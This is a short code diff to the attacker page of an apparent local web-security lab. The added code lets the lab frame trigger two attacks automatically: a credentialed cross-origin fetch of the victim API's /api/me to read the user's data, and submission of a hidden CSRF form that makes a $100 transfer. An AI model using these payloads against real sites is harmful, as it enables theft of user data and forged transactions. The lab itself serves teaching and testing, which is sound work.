@@ -20,3 +20,16 @@ document.querySelector('#claim').addEventListener('click', () => {
   document.querySelector('#csrf').submit();
   loot.textContent = 'Transferencia de $100 a la cuenta 3 enviada.';
 });
+
+// The lab loads this page in a frame, so the attack really comes from this origin
+const LAB = 'http://localhost:3000';
+const auto = new URLSearchParams(location.search).get('auto');
+const report = (text) => window.parent.postMessage(text, LAB);
+
+if (auto === 'cors') {
+  fetch(`${API}/api/me`, { credentials: 'include' })
+    .then(async (response) => report(`${response.status} ${await response.text()}`), () => report('blocked'));
+} else if (auto === 'csrf') {
+  document.querySelector('iframe').addEventListener('load', () => report('sent'));
+  document.querySelector('#csrf').submit();
+}
